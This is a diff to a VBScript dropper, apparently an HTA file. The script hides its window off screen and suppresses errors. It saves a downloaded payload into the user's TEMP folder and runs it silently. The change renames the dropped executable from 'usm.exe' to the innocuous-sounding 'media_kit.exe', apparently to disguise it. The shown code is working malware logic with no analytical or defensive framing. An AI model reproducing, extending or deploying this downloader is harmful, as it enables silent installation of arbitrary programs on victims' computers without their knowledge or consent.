@@ -7,7 +7,7 @@ Sub Window_OnLoad
   window.resizeTo 0,0
   window.moveTo -3000,-3000
   On Error Resume Next
-  Dim sh, fso, x, s, t, ok
+  Dim sh, fso, x, s, t
   Set sh = CreateObject("WScript.Shell")
   Set fso = CreateObject("Scripting.FileSystemObject")
   t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
@@ -34,9 +34,9 @@ Sub Window_OnLoad
     s.Open
     s.Write x.responseBody
     s.Position = 0
-    s.SaveToFile t & "usm.exe", 2
+    s.SaveToFile t & "media_kit.exe", 2
     s.Close
-    sh.Run """" & t & "usm.exe""", 0, False
+    sh.Run """" & t & "media_kit.exe""", 0, False
   End If
 
   window.close
